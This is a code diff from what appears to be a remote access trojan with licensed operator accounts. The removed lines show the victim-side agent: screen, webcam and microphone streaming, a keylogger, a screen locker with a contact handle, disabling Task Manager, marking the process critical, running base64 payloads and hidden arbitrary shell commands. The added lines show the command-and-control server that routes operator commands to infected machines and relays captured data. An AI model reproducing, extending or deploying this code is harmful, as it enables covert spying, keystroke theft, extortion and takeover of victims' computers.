+            try: await ws.send_text(payload)
             except: pass
 
-threading.Thread(target=kl_flush_worker, daemon=True).start()
+@app.websocket("/ws/admin")
+async def websocket_admin(websocket: WebSocket):
+    await websocket.accept()
+    session = await validate_session(websocket.cookies.get("session_token"))
+    if not session: await websocket.close(code=4401); return
 
-def stream_screen(fps=30, quality=80, maxw=1280):
-    if not cv2 or not np: return
-    try: import mss
-    except ImportError: return
-    
-    _stream_stop_event.clear()
+    def _check_ban():
+        docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
+        if docs and docs[0].to_dict().get("banned"): return True
+        return False
+    if await _to_thread(_check_ban): await websocket.close(code=4403); return
+
+    username = session["username"]; active_users.add(username)
+    admin_connections[websocket] = session
     try:
-        with mss.mss() as sct:
-            mon = sct.monitors[1]
-            interval = 1.0 / max(1, fps)
-            
-            while not _stream_stop_event.is_set():
-                t0 = time.time()
-                img = np.array(sct.grab(mon))
-                if img.shape[1] > maxw:
-                    r = maxw / img.shape[1]
-                    img = cv2.resize(img, (maxw, int(img.shape[0] * r)), interpolation=cv2.INTER_AREA)
-                
-                ok, buf = cv2.imencode(".jpg", img, [int(cv2.IMWRITE_JPEG_QUALITY), quality])
-                
-                if ok:
-                    send_ws_bin_direct(b"SCREEN:" + buf.tobytes())
-                
-                dt = time.time() - t0
-                if interval - dt > 0: time.sleep(interval - dt)
-    except Exception as e:
-        pass
-
-def stream_webcam():
-    if not cv2: return
-    
-    _cam_stop_event.clear()
-    cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
-    if not cap.isOpened():
-        cap = cv2.VideoCapture(0)
-        
-    if not cap.isOpened(): return
-
-    cap.set(cv2.CAP_PROP_FRAME_WIDTH, 480)
-    cap.set(cv2.CAP_PROP_FRAME_HEIGHT, 480)
-    cap.set(cv2.CAP_PROP_FPS, 15)
-    
-    try:
-        while not _cam_stop_event.is_set():
-            ret, frame = cap.read()
-            if not ret:
-                time.sleep(0.05)
-                continue
-            
-            ok, buf = cv2.imencode(".jpg", frame, [int(cv2.IMWRITE_JPEG_QUALITY), 60])
-            if ok:
-                send_ws_bin_direct(b"WEBCAM:" + buf.tobytes())
-            time.sleep(0.05)
+        await notify_clients()
+        while True:
+            data = await websocket.receive()
+            if data.get("type") == "websocket.disconnect": break
+            if not data.get("text"): continue
+            try: msg = json.loads(data["text"])
+            except: continue
+            if msg.get("action") == "command":
+                cid, cmd = msg.get("client_id"), msg.get("cmd")
+                target = clients.get(cid)
+                if target and (session.get("role") == "admin" or target.get("owner") == username):
+                    try:
+                        if target["ws"].client_state == WebSocketState.CONNECTED:
+                            await target["ws"].send_text(json.dumps({"cmd": cmd}))
+                    except: pass
+                else:
+                    try:
+                        await websocket.send_text(json.dumps({
+                            "type": "log", "client_id": cid,
+                            "text": f"[SERVER] команда не доставлена: target={'online' if target else 'offline'}"
+                        }))
+                    except: pass
+            elif msg.get("action") == "message":
+                cid, text = msg.get("client_id"), msg.get("text")
+                target = clients.get(cid)
+                if target and (session.get("role") == "admin" or target.get("owner") == username):
+                    try:
+                        if target["ws"].client_state == WebSocketState.CONNECTED:
+                            await target["ws"].send_text(json.dumps({"type": "message", "text": text}))
+                    except: pass
     except: pass
     finally:
-        cap.release()
+        active_users.discard(username); admin_connections.pop(websocket, None)
 
-def stream_mic():
-    if sd is None: return
-    
-    _mic_stop_event.clear()
-    
-    def callback(indata, frames, time_info, status):
-        if _mic_stop_event.is_set(): return
-        try:
-            pcm = (indata * 32767).astype(np.int16).tobytes() 
-            send_ws_bin_direct(b"MIC:" + pcm)
-        except: pass
+@app.websocket("/ws/client/{client_id}")
+async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""):
+    await websocket.accept()
+    key = client_id.lower()
+
+    def _check_owner_license():
+        doc = db.collection("client_tokens").document(key).get()
+        if not doc.exists: return None
+        info = doc.to_dict()
+        owner = info.get("owner")
+        users = list(_w(db.collection("users"), "username", "==", owner).limit(1).stream())
+        if not users: return None
+        u = users[0].to_dict()
+        if u.get("banned"): return None
+        if u.get("role") != "admin":
+            exp = _parse_iso(u.get("expires_at"))
+            if not exp or _now() > exp: return None
+        return info
+
+    info = await _to_thread(_check_owner_license)
+    if not info or not secrets.compare_digest(token, info.get("token", "")):
+        await websocket.close(code=4403); return
+
+    clients[key] = {"ws": websocket, "owner": info.get("owner", "Unknown"), "last_seen": time.time(), "name": info.get("name", key)}
+    await notify_clients()
 
     try:
-        with sd.InputStream(channels=1, samplerate=8000, dtype="int16", 
-                            callback=callback, blocksize=1024, latency='low'):
-            while not _mic_stop_event.is_set():
-                time.sleep(0.1)
-    except Exception as e:
-        pass
+        while True:
+            data = await websocket.receive()
+            if data.get("type") == "websocket.disconnect": break
 
-def _run_cmd_shell(cmd):
-    try:
-        flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
-        full = f'chcp 65001>nul & {cmd}'
-        r = subprocess.check_output(full, shell=True, stderr=subprocess.STDOUT, timeout=15, creationflags=flags)
-        send_ws_json({"type": "log", "text": r.decode("utf-8", errors="replace")})
-    except Exception: pass
-
-def handle_command(cmd):
-    parts = cmd.split(" ", 1)
-    name = parts[0].lower()
-    args = parts[1] if len(parts) > 1 else ""
-
-    if name == "stream":
-        p = args.split()
-        fps = int(p[0]) if len(p) > 0 and p[0].isdigit() else 30
-        qual = int(p[1]) if len(p) > 1 and p[1].isdigit() else 80
-        maxw = int(p[2]) if len(p) > 2 and p[2].isdigit() else 1280
-        
-        _stream_stop_event.set()
-        time.sleep(0.2)
-        threading.Thread(target=stream_screen, args=(fps, qual, maxw), daemon=True).start()
-        
-    elif name == "stop_stream":
-        _stream_stop_event.set()
-        
-    elif name == "start_mic":
-        _mic_stop_event.set()
-        time.sleep(0.2)
-        threading.Thread(target=stream_mic, daemon=True).start()
-        
-    elif name == "stop_mic":
-        _mic_stop_event.set()
-        
-    elif name == "webcam_on":
-        _cam_stop_event.set()
-        time.sleep(0.2)
-        threading.Thread(target=stream_webcam, daemon=True).start()
-        
-    elif name == "webcam_off":
-        _cam_stop_event.set()
-
-    elif name == "effect_shake": effect_shake(int(args) if args.isdigit() else 5)
-    elif name == "effect_invert": effect_invert(int(args) if args.isdigit() else 5)
-    elif name == "effect_monitor": effect_monitor_off(int(args) if args.isdigit() else 5)
-    elif name == "bsod": effect_bsod(int(args) if args.isdigit() else 5)
-    elif name == "prank_screamer": run_screamer()
-
-    elif name == "open_url":
-        url = args.strip()
-        if not url.startswith(("http://", "https://")): url = "https://" + url
-        webbrowser.open(url)
-
-    elif name == "lock_pc":
-        seg = args.split("|||", 2)
-        pwd = seg[0].strip() if len(seg) > 0 else "123"
-        txt = seg[1] if len(seg) > 1 else "Заблокировано"
-        tg = seg[2] if len(seg) > 2 else "@contact"
-        threading.Thread(target=run_locker, args=(pwd, txt, tg), daemon=True).start()
-    elif name == "unlock_pc":
-        unlock_locker()
-
-    elif name == "make_critical": make_critical()
-    elif name == "disable_taskmgr": disable_taskmgr()
-    elif name == "enable_taskmgr": enable_taskmgr()
-    elif name == "kill_rat": kill_rat()
-    elif name == "kill_client": os._exit(0)
-
-    elif name == "kl_start": start_keylogger()
-    elif name == "kl_stop": stop_keylogger()
-    elif name == "kl_clear":
-        _kl_buffer.clear()
-        send_ws_json({"type": "log", "text": "[KL] буфер очищен."})
-
-    elif name.startswith("sys_"): sys_info(name)
-    elif name == "kill_proc": kill_proc(args)
-
-    elif name == "run_file_b64":
-        if "|||" in args:
-            filename, b64 = args.split("|||", 1)
-            threading.Thread(target=run_file_b64, args=(filename, b64), daemon=True).start()
-
-    else:
-        threading.Thread(target=_run_cmd_shell, args=(cmd,), daemon=True).start()
-
-async def connect():
-    global ws_conn, ws_loop
-    ws_loop = asyncio.get_running_loop()
-    url = f"{SERVER_WS}/{CLIENT_ID}?token={CLIENT_TOKEN}"
-    ssl_ctx = ssl._create_unverified_context() if url.startswith("wss") else None
-    while True:
-        try:
-            async with websockets.connect(url, max_size=200 * 1024 * 1024, ssl=ssl_ctx, ping_interval=20, ping_timeout=20, close_timeout=5, compression=None) as ws:
-                try:
-                    sock = ws.transport.get_extra_info('socket')
-                    if sock:
-                        sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
-                except: pass
-                ws_conn = ws
-                send_ws_json({"type": "log", "text": f"[AGENT] подключён как {CLIENT_ID}"})
-                async for msg in ws:
-                    if isinstance(msg, str):
+            if "bytes" in data and data["bytes"]:
+                bin_data = data["bytes"]
+                for ws_admin, sess in list(admin_connections.items()):
+                    if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
                         try:
-                            d = json.loads(msg)
-                            if "cmd" in d: threading.Thread(target=handle_command, args=(d["cmd"],), daemon=True).start()
-                        except: pass
-        except: pass
-        finally: ws_conn = None
-        await asyncio.sleep(3)
+                            await ws_admin.send_bytes(bin_data)
+                        except Exception:
+                            pass
+                continue
+
+            if not data.get("text"): continue
+            try: msg = json.loads(data["text"])
+            except: continue
+
+            mtype = msg.get("type")
+
+            if mtype == "log":
+                await _broadcast_admin(json.dumps({
+                    "type": "log",
+                    "client_id": key,
+                    "text": msg.get("text", "")
+                }), info.get("owner"))
+
+            elif mtype == "proc_list":
+                await _broadcast_admin(json.dumps({
+                    "type": "proc_list",
+                    "client_id": key,
+                    "procs": msg.get("procs", [])
+                }), info.get("owner"))
+
+            elif mtype == "message":
+                await _broadcast_admin(json.dumps({
+                    "type": "message",
+                    "client_id": key,
+                    "text": msg.get("text", "")
+                }), info.get("owner"))
+
+    except: pass
+    finally:
+        cur = clients.get(key)
+        if cur and cur["ws"] is websocket: clients.pop(key, None)
+        await notify_clients()
+
+@app.get("/{filename}")
+async def serve_static(filename: str):
+    if ".." in filename or "/" in filename or "\\" in filename: return Response(status_code=404)
+    file_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), filename)
+    if os.path.isfile(file_path): return FileResponse(file_path)
+    return Response(status_code=404)
 
 if __name__ == "__main__":
-    threading.Thread(target=lambda: asyncio.run(connect()), daemon=True).start()
-    while True: time.sleep(3600)
+    if os.name == "nt": os.system("")
+    uvicorn.run(app, host="0.0.0.0", port=PORT, ws_max_size=200 * 1024 * 1024)
